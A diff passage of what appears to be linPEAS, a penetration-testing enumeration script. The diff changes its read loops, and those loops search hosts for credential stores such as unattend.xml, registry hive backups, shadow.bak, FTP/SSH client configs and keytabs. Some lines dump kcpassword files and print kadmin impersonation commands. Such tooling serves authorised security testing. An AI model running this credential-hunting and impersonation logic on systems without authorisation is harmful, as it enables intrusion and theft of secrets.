+    if ! [ "`echo \"$PSTORAGE_WINDOWS\" | grep -E \"bash\.exe$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "bash.exe"; fi; fi; printf "%s" "$PSTORAGE_WINDOWS" | grep -E "bash\.exe$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,bash\.exe$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_WINDOWS\" | grep -E \"datasources\.xml$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "datasources.xml"; fi; fi; printf "%s" "$PSTORAGE_WINDOWS" | grep -E "datasources\.xml$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,datasources\.xml$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_WINDOWS\" | grep -E \"default\.sav$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "default.sav"; fi; fi; printf "%s" "$PSTORAGE_WINDOWS" | grep -E "default\.sav$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,default\.sav$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_WINDOWS\" | grep -E \"drives\.xml$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "drives.xml"; fi; fi; printf "%s" "$PSTORAGE_WINDOWS" | grep -E "drives\.xml$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,drives\.xml$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_WINDOWS\" | grep -E \"groups\.xml$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "groups.xml"; fi; fi; printf "%s" "$PSTORAGE_WINDOWS" | grep -E "groups\.xml$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,groups\.xml$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_WINDOWS\" | grep -E \"https-xampp\.conf$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "https-xampp.conf"; fi; fi; printf "%s" "$PSTORAGE_WINDOWS" | grep -E "https-xampp\.conf$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,https-xampp\.conf$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_WINDOWS\" | grep -E \"https\.conf$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "https.conf"; fi; fi; printf "%s" "$PSTORAGE_WINDOWS" | grep -E "https\.conf$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,https\.conf$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_WINDOWS\" | grep -E \"iis6\.log$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "iis6.log"; fi; fi; printf "%s" "$PSTORAGE_WINDOWS" | grep -E "iis6\.log$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,iis6\.log$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_WINDOWS\" | grep -E \"index\.dat$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "index.dat"; fi; fi; printf "%s" "$PSTORAGE_WINDOWS" | grep -E "index\.dat$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,index\.dat$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_WINDOWS\" | grep -E \"my\.cnf$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "my.cnf"; fi; fi; printf "%s" "$PSTORAGE_WINDOWS" | grep -E "my\.cnf$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,my\.cnf$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_WINDOWS\" | grep -E \"my\.ini$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "my.ini"; fi; fi; printf "%s" "$PSTORAGE_WINDOWS" | grep -E "my\.ini$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,my\.ini$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_WINDOWS\" | grep -E \"ntuser\.dat$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "ntuser.dat"; fi; fi; printf "%s" "$PSTORAGE_WINDOWS" | grep -E "ntuser\.dat$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,ntuser\.dat$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_WINDOWS\" | grep -E \"pagefile\.sys$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "pagefile.sys"; fi; fi; printf "%s" "$PSTORAGE_WINDOWS" | grep -E "pagefile\.sys$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,pagefile\.sys$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_WINDOWS\" | grep -E \"printers\.xml$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "printers.xml"; fi; fi; printf "%s" "$PSTORAGE_WINDOWS" | grep -E "printers\.xml$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,printers\.xml$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_WINDOWS\" | grep -E \"recentservers\.xml$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "recentservers.xml"; fi; fi; printf "%s" "$PSTORAGE_WINDOWS" | grep -E "recentservers\.xml$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,recentservers\.xml$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_WINDOWS\" | grep -E \"scclient\.exe$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "scclient.exe"; fi; fi; printf "%s" "$PSTORAGE_WINDOWS" | grep -E "scclient\.exe$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,scclient\.exe$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_WINDOWS\" | grep -E \"scheduledtasks\.xml$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "scheduledtasks.xml"; fi; fi; printf "%s" "$PSTORAGE_WINDOWS" | grep -E "scheduledtasks\.xml$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,scheduledtasks\.xml$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_WINDOWS\" | grep -E \"security\.sav$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "security.sav"; fi; fi; printf "%s" "$PSTORAGE_WINDOWS" | grep -E "security\.sav$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,security\.sav$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_WINDOWS\" | grep -E \"server\.xml$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "server.xml"; fi; fi; printf "%s" "$PSTORAGE_WINDOWS" | grep -E "server\.xml$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,server\.xml$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_WINDOWS\" | grep -E \"setupinfo$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "setupinfo"; fi; fi; printf "%s" "$PSTORAGE_WINDOWS" | grep -E "setupinfo$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,setupinfo$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_WINDOWS\" | grep -E \"setupinfo\.bak$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "setupinfo.bak"; fi; fi; printf "%s" "$PSTORAGE_WINDOWS" | grep -E "setupinfo\.bak$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,setupinfo\.bak$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_WINDOWS\" | grep -E \"sitemanager\.xml$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "sitemanager.xml"; fi; fi; printf "%s" "$PSTORAGE_WINDOWS" | grep -E "sitemanager\.xml$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,sitemanager\.xml$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_WINDOWS\" | grep -E \"sites\.ini$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "sites.ini"; fi; fi; printf "%s" "$PSTORAGE_WINDOWS" | grep -E "sites\.ini$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,sites\.ini$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_WINDOWS\" | grep -E \"software$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "software"; fi; fi; printf "%s" "$PSTORAGE_WINDOWS" | grep -E "software$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,software$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_WINDOWS\" | grep -E \"software\.sav$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "software.sav"; fi; fi; printf "%s" "$PSTORAGE_WINDOWS" | grep -E "software\.sav$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,software\.sav$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_WINDOWS\" | grep -E \"sysprep\.inf$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "sysprep.inf"; fi; fi; printf "%s" "$PSTORAGE_WINDOWS" | grep -E "sysprep\.inf$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,sysprep\.inf$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_WINDOWS\" | grep -E \"sysprep\.xml$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "sysprep.xml"; fi; fi; printf "%s" "$PSTORAGE_WINDOWS" | grep -E "sysprep\.xml$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,sysprep\.xml$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_WINDOWS\" | grep -E \"system\.sav$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "system.sav"; fi; fi; printf "%s" "$PSTORAGE_WINDOWS" | grep -E "system\.sav$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,system\.sav$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_WINDOWS\" | grep -E \"unattend\.inf$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "unattend.inf"; fi; fi; printf "%s" "$PSTORAGE_WINDOWS" | grep -E "unattend\.inf$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,unattend\.inf$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_WINDOWS\" | grep -E \"unattend\.txt$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "unattend.txt"; fi; fi; printf "%s" "$PSTORAGE_WINDOWS" | grep -E "unattend\.txt$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,unattend\.txt$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_WINDOWS\" | grep -E \"unattend\.xml$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "unattend.xml"; fi; fi; printf "%s" "$PSTORAGE_WINDOWS" | grep -E "unattend\.xml$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,unattend\.xml$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_WINDOWS\" | grep -E \"unattended\.xml$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "unattended.xml"; fi; fi; printf "%s" "$PSTORAGE_WINDOWS" | grep -E "unattended\.xml$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,unattended\.xml$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_WINDOWS\" | grep -E \"wcx_ftp\.ini$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "wcx_ftp.ini"; fi; fi; printf "%s" "$PSTORAGE_WINDOWS" | grep -E "wcx_ftp\.ini$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,wcx_ftp\.ini$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_WINDOWS\" | grep -E \"ws_ftp\.ini$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "ws_ftp.ini"; fi; fi; printf "%s" "$PSTORAGE_WINDOWS" | grep -E "ws_ftp\.ini$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,ws_ftp\.ini$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_WINDOWS\" | grep -E \"web.*\.config$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "web*.config"; fi; fi; printf "%s" "$PSTORAGE_WINDOWS" | grep -E "web.*\.config$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,web.*\.config$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_WINDOWS\" | grep -E \"winscp\.ini$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "winscp.ini"; fi; fi; printf "%s" "$PSTORAGE_WINDOWS" | grep -E "winscp\.ini$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,winscp\.ini$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_WINDOWS\" | grep -E \"wsl\.exe$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "wsl.exe"; fi; fi; printf "%s" "$PSTORAGE_WINDOWS" | grep -E "wsl\.exe$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,wsl\.exe$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_WINDOWS\" | grep -E \"plum\.sqlite$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "plum.sqlite"; fi; fi; printf "%s" "$PSTORAGE_WINDOWS" | grep -E "plum\.sqlite$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,plum\.sqlite$,${SED_RED},"; done; echo "";
 fi
 
 
 if [ "$PSTORAGE_OFBIZ_EMBEDDED_DERBY_DATABASE" ] || [ "$DEBUG" ]; then
   print_2title "Analyzing OFBiz embedded Derby database Files (limit 70)"
-    if ! [ "`echo \"$PSTORAGE_OFBIZ_EMBEDDED_DERBY_DATABASE\" | grep -E \"service\.properties$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "service.properties"; fi; fi; printf "%s" "$PSTORAGE_OFBIZ_EMBEDDED_DERBY_DATABASE" | grep -E "service\.properties$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,service\.properties$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_OFBIZ_EMBEDDED_DERBY_DATABASE\" | grep -E \"service\.properties$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "service.properties"; fi; fi; printf "%s" "$PSTORAGE_OFBIZ_EMBEDDED_DERBY_DATABASE" | grep -E "service\.properties$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,service\.properties$,${SED_RED},"; done; echo "";
 fi
 
 
 if [ "$PSTORAGE_PROXMOX_VE_HOST_BACKUPS" ] || [ "$DEBUG" ]; then
   print_2title "Analyzing Proxmox VE host backups Files (limit 70)"
-    if ! [ "`echo \"$PSTORAGE_PROXMOX_VE_HOST_BACKUPS\" | grep -E \"pve-host-.*\.tar\.gz$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "pve-host-*.tar.gz"; fi; fi; printf "%s" "$PSTORAGE_PROXMOX_VE_HOST_BACKUPS" | grep -E "pve-host-.*\.tar\.gz$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,pve-host-.*\.tar\.gz$,${SED_RED},"; done; echo "";
-    if ! [ "`echo \"$PSTORAGE_PROXMOX_VE_HOST_BACKUPS\" | grep -E \"proxmox_backup_.*\.tar\.gz$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "proxmox_backup_*.tar.gz"; fi; fi; printf "%s" "$PSTORAGE_PROXMOX_VE_HOST_BACKUPS" | grep -E "proxmox_backup_.*\.tar\.gz$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,proxmox_backup_.*\.tar\.gz$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_PROXMOX_VE_HOST_BACKUPS\" | grep -E \"pve-host-.*\.tar\.gz$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "pve-host-*.tar.gz"; fi; fi; printf "%s" "$PSTORAGE_PROXMOX_VE_HOST_BACKUPS" | grep -E "pve-host-.*\.tar\.gz$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,pve-host-.*\.tar\.gz$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_PROXMOX_VE_HOST_BACKUPS\" | grep -E \"proxmox_backup_.*\.tar\.gz$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "proxmox_backup_*.tar.gz"; fi; fi; printf "%s" "$PSTORAGE_PROXMOX_VE_HOST_BACKUPS" | grep -E "proxmox_backup_.*\.tar\.gz$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,proxmox_backup_.*\.tar\.gz$,${SED_RED},"; done; echo "";
 fi
 
 
 if [ "$PSTORAGE_SHADOW_BACKUP_CANDIDATES" ] || [ "$DEBUG" ]; then
   print_2title "Analyzing Shadow backup candidates Files (limit 70)"
-    if ! [ "`echo \"$PSTORAGE_SHADOW_BACKUP_CANDIDATES\" | grep -E \"shadow\.bak$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "shadow.bak"; fi; fi; printf "%s" "$PSTORAGE_SHADOW_BACKUP_CANDIDATES" | grep -E "shadow\.bak$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,shadow\.bak$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_SHADOW_BACKUP_CANDIDATES\" | grep -E \"shadow\.bak$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "shadow.bak"; fi; fi; printf "%s" "$PSTORAGE_SHADOW_BACKUP_CANDIDATES" | grep -E "shadow\.bak$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,shadow\.bak$,${SED_RED},"; done; echo "";
 fi
 
 
 if [ "$PSTORAGE_CRONTAB_UI" ] || [ "$DEBUG" ]; then
   print_2title "Analyzing Crontab-UI Files (limit 70)"
-    if ! [ "`echo \"$PSTORAGE_CRONTAB_UI\" | grep -E \"crontab\.db$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "crontab.db"; fi; fi; printf "%s" "$PSTORAGE_CRONTAB_UI" | grep -E "crontab\.db$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,crontab\.db$,${SED_RED},"; done; echo "";
-    if ! [ "`echo \"$PSTORAGE_CRONTAB_UI\" | grep -E \"crontab-ui\.service$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "crontab-ui.service"; fi; fi; printf "%s" "$PSTORAGE_CRONTAB_UI" | grep -E "crontab-ui\.service$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,crontab-ui\.service$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_CRONTAB_UI\" | grep -E \"crontab\.db$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "crontab.db"; fi; fi; printf "%s" "$PSTORAGE_CRONTAB_UI" | grep -E "crontab\.db$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,crontab\.db$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_CRONTAB_UI\" | grep -E \"crontab-ui\.service$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "crontab-ui.service"; fi; fi; printf "%s" "$PSTORAGE_CRONTAB_UI" | grep -E "crontab-ui\.service$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,crontab-ui\.service$,${SED_RED},"; done; echo "";
 fi
 
 
 if [ "$PSTORAGE_VELOCIRAPTOR_SERVER_CONFIGURATION_CANDIDATE" ] || [ "$DEBUG" ]; then
   print_2title "Analyzing Velociraptor server configuration candidate Files (limit 70)"
-    if ! [ "`echo \"$PSTORAGE_VELOCIRAPTOR_SERVER_CONFIGURATION_CANDIDATE\" | grep -E \"server\.config\.yaml$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "server.config.yaml"; fi; fi; printf "%s" "$PSTORAGE_VELOCIRAPTOR_SERVER_CONFIGURATION_CANDIDATE" | grep -E "server\.config\.yaml$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,server\.config\.yaml$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_VELOCIRAPTOR_SERVER_CONFIGURATION_CANDIDATE\" | grep -E \"server\.config\.yaml$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "server.config.yaml"; fi; fi; printf "%s" "$PSTORAGE_VELOCIRAPTOR_SERVER_CONFIGURATION_CANDIDATE" | grep -E "server\.config\.yaml$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,server\.config\.yaml$,${SED_RED},"; done; echo "";
 fi
 
 
 if [ "$PSTORAGE_SOLAR_PUTTY_SESSION_STORES" ] || [ "$DEBUG" ]; then
   print_2title "Analyzing Solar-PuTTY session stores Files (limit 70)"
-    if ! [ "`echo \"$PSTORAGE_SOLAR_PUTTY_SESSION_STORES\" | grep -E \"sessions-backup\.dat$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "sessions-backup.dat"; fi; fi; printf "%s" "$PSTORAGE_SOLAR_PUTTY_SESSION_STORES" | grep -E "sessions-backup\.dat$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,sessions-backup\.dat$,${SED_RED},"; done; echo "";
-    if ! [ "`echo \"$PSTORAGE_SOLAR_PUTTY_SESSION_STORES\" | grep -E \"data\.dat$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "data.dat"; fi; fi; printf "%s" "$PSTORAGE_SOLAR_PUTTY_SESSION_STORES" | grep -E "data\.dat$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,data\.dat$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_SOLAR_PUTTY_SESSION_STORES\" | grep -E \"sessions-backup\.dat$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "sessions-backup.dat"; fi; fi; printf "%s" "$PSTORAGE_SOLAR_PUTTY_SESSION_STORES" | grep -E "sessions-backup\.dat$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,sessions-backup\.dat$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_SOLAR_PUTTY_SESSION_STORES\" | grep -E \"data\.dat$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "data.dat"; fi; fi; printf "%s" "$PSTORAGE_SOLAR_PUTTY_SESSION_STORES" | grep -E "data\.dat$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,data\.dat$,${SED_RED},"; done; echo "";
 fi
 
 
 if [ "$PSTORAGE_OPENFIRE_LOCAL_CONFIGURATION_AND_DATABASE" ] || [ "$DEBUG" ]; then
   print_2title "Analyzing Openfire local configuration and database Files (limit 70)"
-    if ! [ "`echo \"$PSTORAGE_OPENFIRE_LOCAL_CONFIGURATION_AND_DATABASE\" | grep -E \"openfire\.xml$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "openfire.xml"; fi; fi; printf "%s" "$PSTORAGE_OPENFIRE_LOCAL_CONFIGURATION_AND_DATABASE" | grep -E "openfire\.xml$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,openfire\.xml$,${SED_RED},"; done; echo "";
-    if ! [ "`echo \"$PSTORAGE_OPENFIRE_LOCAL_CONFIGURATION_AND_DATABASE\" | grep -E \"openfire\.script$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "openfire.script"; fi; fi; printf "%s" "$PSTORAGE_OPENFIRE_LOCAL_CONFIGURATION_AND_DATABASE" | grep -E "openfire\.script$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,openfire\.script$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_OPENFIRE_LOCAL_CONFIGURATION_AND_DATABASE\" | grep -E \"openfire\.xml$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "openfire.xml"; fi; fi; printf "%s" "$PSTORAGE_OPENFIRE_LOCAL_CONFIGURATION_AND_DATABASE" | grep -E "openfire\.xml$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,openfire\.xml$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_OPENFIRE_LOCAL_CONFIGURATION_AND_DATABASE\" | grep -E \"openfire\.script$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "openfire.script"; fi; fi; printf "%s" "$PSTORAGE_OPENFIRE_LOCAL_CONFIGURATION_AND_DATABASE" | grep -E "openfire\.script$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,openfire\.script$,${SED_RED},"; done; echo "";
 fi
 
 
@@ -21234,8 +21234,8 @@ if check_mitre_filter "T1552.001"; then
 if [ "$PSTORAGE_FREEIPA" ] || [ "$DEBUG" ]; then
   print_2title "Analyzing FreeIPA Files (limit 70)"
     ipa_exists="$(command -v ipa)"; if [ "$ipa_exists" ]; then print_info "https://book.hacktricks.wiki/en/linux-hardening/software-information/freeipa-pentesting.html"; fi
-    if ! [ "`echo \"$PSTORAGE_FREEIPA\" | grep -E \"ipa$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "ipa"; fi; fi; printf "%s" "$PSTORAGE_FREEIPA" | grep -E "ipa$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,ipa$,${SED_RED},"; find "$f" -name "default.conf" | while read ff; do ls -ld "$ff" | sed -${E} "s,default.conf,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$"; done; echo "";done; echo "";
-    if ! [ "`echo \"$PSTORAGE_FREEIPA\" | grep -E \"dirsrv$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "dirsrv"; fi; fi; printf "%s" "$PSTORAGE_FREEIPA" | grep -E "dirsrv$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,dirsrv$,${SED_RED},"; find "$f" -name "id2rntry.db" | while read ff; do ls -ld "$ff" | sed -${E} "s,id2rntry.db,${SED_RED},"; done; echo "";done; echo "";
+    if ! [ "`echo \"$PSTORAGE_FREEIPA\" | grep -E \"ipa$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "ipa"; fi; fi; printf "%s" "$PSTORAGE_FREEIPA" | grep -E "ipa$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,ipa$,${SED_RED},"; find "$f" -name "default.conf" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,default.conf,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$"; done; echo "";done; echo "";
+    if ! [ "`echo \"$PSTORAGE_FREEIPA\" | grep -E \"dirsrv$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "dirsrv"; fi; fi; printf "%s" "$PSTORAGE_FREEIPA" | grep -E "dirsrv$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,dirsrv$,${SED_RED},"; find "$f" -name "id2rntry.db" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,id2rntry.db,${SED_RED},"; done; echo "";done; echo "";
 fi
 
 
@@ -21446,7 +21446,7 @@ if check_mitre_filter "T1555.001"; then
 if [ "$PSTORAGE_KCPASSWORD" ] || [ "$DEBUG" ]; then
   print_2title "Analyzing kcpassword files" "T1555.001"
   print_info "https://book.hacktricks.wiki/en/macos-hardening/macos-security-and-privilege-escalation/macos-files-folders-and-binaries/macos-sensitive-locations.html#kcpassword"
-  printf "%s\n" "$PSTORAGE_KCPASSWORD" | while read f; do
+  printf "%s\n" "$PSTORAGE_KCPASSWORD" | while IFS= read -r f; do
     echo "$f" | sed -${E} "s,.*,${SED_RED},"
     base64 "$f" 2>/dev/null | sed -${E} "s,.*,${SED_RED},"
   done
@@ -21482,7 +21482,7 @@ if [ "$kadmin_exists" ] || [ "$klist_exists" ] || [ "$kinit_exists" ] || [ "$PST
         echo ""
         echo "keytab file found, you may be able to impersonate some kerberos principals and add users or modify passwords"
         klist -k "$f" 2>/dev/null | sed -${E} "s,.*,${SED_RED},g"
-        printf "$(klist -k $f 2>/dev/null)\n" | awk '{print $2}' | while read l; do
+        printf "$(klist -k $f 2>/dev/null)\n" | awk '{print $2}' | while IFS= read -r l; do
           if [ "$l" ] && echo "$l" | grep -q "@"; then
             printf "$ITALIC  --- Impersonation command: ${NC}kadmin -k -t /etc/krb5.keytab -p \"$l\"\n" | sed -${E} "s,$l,${SED_RED},g"
             #kadmin -k -t /etc/krb5.keytab -p "$l" -q getprivs 2>/dev/null #This should show the permissions of each impersoanted user, the thing is that in a test it showed that every user had the same permissions (even if they didn't). So this test isn't valid
@@ -21517,7 +21517,7 @@ fi
 if check_mitre_filter "T1190"; then
 if [ "$PSTORAGE_LOG4SHELL" ] || [ "$DEBUG" ]; then
   print_2title "Searching Log4Shell vulnerable libraries" "T1190"
